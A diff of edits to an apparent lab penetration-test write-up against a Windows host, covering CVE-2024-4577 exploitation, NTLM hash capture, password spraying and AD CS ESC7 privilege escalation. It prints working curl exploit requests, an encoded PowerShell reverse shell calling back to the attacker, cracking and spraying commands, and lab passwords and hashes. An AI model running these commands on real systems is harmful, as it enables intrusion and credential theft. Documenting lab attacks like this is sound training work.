@@ -20,7 +20,7 @@ Across sessions between July 11 and July 18, 2026, full administrative access wa
 * **Unpatched Web Stack (Initial Access):** An exposed XAMPP 8.1.25 instance on TCP 8888 was vulnerable to **CVE-2024-4577**, enabling unauthenticated command execution (`rce.flag`) and a PowerShell reverse shell running as `standoff\httpd`.
 
 
-* **Coerced Auth & Password Reuse:** Triggering outbound authentication to Responder yielded an NTLMv2 hash for `httpd` that cracked rapidly to `RMysteriol`. Password spraying confirmed reuse on `marat.kiselev` account, opening interactive Windows SSH access on port 22.
+* **Coerced Auth & Password Reuse:** Triggering outbound authentication to Responder yielded an NTLMv2 hash for `httpd` that cracked rapidly to `RMysterio1`. Password spraying confirmed reuse on `marat.kiselev` account, opening interactive Windows SSH access on port 22.
 
 
 * **Exposed PowerShell Secret & ESC7 Abuse:** `C:\Users\marat.kiselev\Documents\creds_for_scripts.xml` contained DPAPI-protected credentials for `emma.shutova@standoff.stf` (`89-news-MOSCOW-wire-13`), recoverable in-context via `Import-Clixml`. Enumeration of the `standoff-CARBON-CA-2` CA revealed overly permissive **ESC7** rights (`ManageCa` and `ManageCertificates`) for Emma Shutova. Manipulating CA/template state, submitting a `SubCA` request for `Administrator` (Request ID 89), force-issuing it, and authenticating with the PFX yielded the Administrator NT hash (`2025795511c87497c788b762fe6321ac`).
@@ -37,7 +37,7 @@ Across sessions between July 11 and July 18, 2026, full administrative access wa
 | Phase | Vector / Artifact | Outcome |
 | --- | --- | --- |
 | Initial Access | XAMPP 8.1.25 (CVE-2024-4577) on `:8888`| RCE (`rce.flag`) + shell as `standoff\httpd`|
-| Credential Access | Responder NTLMv2 capture + Hashcat |Cracked `RMysteriol`; sprayed to `marat.kiselev`|
+| Credential Access | Responder NTLMv2 capture + Hashcat |Cracked `RMysterio1`; sprayed to `marat.kiselev`|
 | Lateral Movement | OpenSSH (`:22`) + `creds_for_scripts.xml` | Recovered `emma.shutova` credentials via `Import-Clixml`|
 | Privilege Escalation | AD CS ESC7 on `standoff-CARBON-CA-2` | Issued `Administrator` cert; extracted NT hash|
 | Execution & Impact | Evil-WinRM (`:5985`) pass-the-hash | Bypassed SMB/WMI blocks; read `lpe.flag` & `ue.flag`|
@@ -186,11 +186,11 @@ Service detection performed. Please report any incorrect results at https://nmap
 ## XAMPP and CVE-2024-4577
 
 - Port 8888 hosted a XAMPP web server.
-- And nmap in the previous scan further identified the path `/dashboard` on this server.
+- And nmap in the previous scan, nmap further identified the path `/dashboard` on this server.
 
 ![XAMPP Server](./01.png)
 
-- The version of XAMPP was 8.1.25, and a quick vulnerability search shows that it is vulnerable
+- The version of XAMPP was 8.1.25, and a quick vulnerability search showed that it is vulnerable
 to **CVE-2024-4577**. This is a critical PHP-CGI argument injection on Windows that lets attackers
 leak script source code or execute arbitrary code remotely.
 - This vulnerability lets us pass input via the request body to the PHP interpreter and execute
@@ -201,15 +201,15 @@ of the vulnerability.
 ```
 curl -XPOST -d '<?php echo 1+1;?>' 'http://carbon.standalone.stf:8888/?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input' -x http://localhost:8080
 ```
-- We achieved the expected output of `2`, suggesting the RCE is present.
+- The expected output of `2` was achieved, suggesting the RCE is present.
 
 ![Testing CVE-2024-4577](./02.png)
 
-- In BurpSuite, the request captured from the curl command was as follows:
+- In BurpSuite, the request captured from the curl command looked as follows:
 
 ![Payload in burp](./03.png)
 
-- Using the vulnerability, we can get the first flag from the machine `rce.flag`.
+- Using this vulnerability, the first flag was obtained from the machine `rce.flag`.
 
 ```
 curl -XPOST -d "<?php system('type C:\\\\rce.flag 2>&1');?>" 'http://carbon.standalone.stf:8888/?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input' -x http://localhost:8080
@@ -219,7 +219,7 @@ ff985fdb-ead2-4d94-93f4-643f208d8ab6
 ### Obtain a Reverse Shell
 
 - A powershell reverse shell one-liner was generated with `msfvenom`, and embedded in the request payload.
-- The reverse shell will connect back to a netcat listener on our attack machine and grant use command line access on the target.
+- The reverse shell connects back to a netcat listener on our attacker machine and grants a command line access to the target.
 
 ```
 curl -XPOST -d "<?php system('powershell.exe -nop -w hidden -e aQBmACgAWwBJAG4AdABQAHQAcgBdADoAOgBTAGkAegBlACAALQ.....MAKQA7AA==');?>" 'http://carbon.standalone.stf:8888/?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input' -x http://localhost:8080
@@ -230,7 +230,7 @@ curl -XPOST -d "<?php system('powershell.exe -nop -w hidden -e aQBmACgAWwBJAG4Ad
 
 ## Initiating outbound-authentication and collect credentials
 
-- With our attacker machine at `10.127.199.182`, we start the tool `responder` on it,
+- With the attacker machine at `10.127.199.182`, we start the tool `responder` on it,
 
 ```
 sudo responder -I tun0
@@ -247,7 +247,7 @@ server, and capture its NTMLv2 hash.
 
 ![NTLMv2 hash captured via responder](./05.png)
 
-- The NTLMv2-SSP hash is then stored into a file, and cracked with the tool `hashcat` using the `rockyou.txt` dictionary, located in parrot OS at `/usr/share/wordlist/rockyou.txt`.
+- The NTLMv2-SSP hash is then stored in a file and cracked with `hashcat` using the `rockyou.txt` dictionary, located in Parrot OS at `/usr/share/wordlist/rockyou.txt`.
 
 ```
 hashcat -m 5600 -a3 ./hash.txt ./rockyou.txt
@@ -273,7 +273,7 @@ were found on the target.
 24.03.2025  18:27    <DIR>          ptdadmin
 ```
 
-- Further more, with the `net user` command, we get a better idea of all account names configured on the machine (including AD accounts).
+- Furthermore, with the `net user` command, we get a better idea of all account names configured on the machine (including AD accounts).
 
 ```
 <SNIP>
@@ -286,7 +286,7 @@ arkadij.belskij          arkadij.galkin           artem.kondratev
 <SNIP>
 ```
 
-- A user list file was out of all these usernames called `users.txt`, and the earlier cracked password was sprayed against all these usernames to find instances of password reuse.
+- A usernames list file was built out of all these usernames called `users.txt`, and the earlier cracked password was sprayed against all these usernames to find instances of password reuse.
 
 ```
 nxc smb carbon.standalone.stf -u users.txt -p 'RMysterio1' --continue-on-success | grep -v 'STATUS_LOGON_FAILURE'
@@ -298,14 +298,14 @@ nxc smb carbon.standalone.stf -u users.txt -p 'RMysterio1' --continue-on-success
 
 ![password reuse on marat.kiselev](./08.png)
 
-- The same password also worked for the account `marat.kiselev` over SSH, granting a full interactive shell as the user.
+- The same password also worked for the account `marat.kiselev` over SSH, granting a fully interactive shell as the user.
 
 ![password reuse on marat.kiselev over SSH](./09.png)
 
 
 ## SSH Access
 
-- With SSH access to the target as `marat.kislev`, the first thing we did was to list the privileges of this user.
+- With SSH access to the target as `marat.kiselev`, the first done was to list the privileges of this user.
 
 ```
 ssh marat.kiselev@carbon.standalone.stf
@@ -346,7 +346,7 @@ standoff\marat.kiselev@CARBON C:\Users\marat.kiselev>dir Documents
 ```
 
 - This file seems to have been created by the `Export-Clixml` command, used when we need to export the credentials
-of an account into a file which a script can import using the `Import-Clixml` command.
+of an account into a file which a powershell script can import using the `Import-Clixml` command.
 - The clixml format is an xml format used by Microsoft for storing deeply nested powershell objects into XML.
 - By using the `Import-Clixml` command, we can recover back the cleartext credentials of the account associated to file.
 
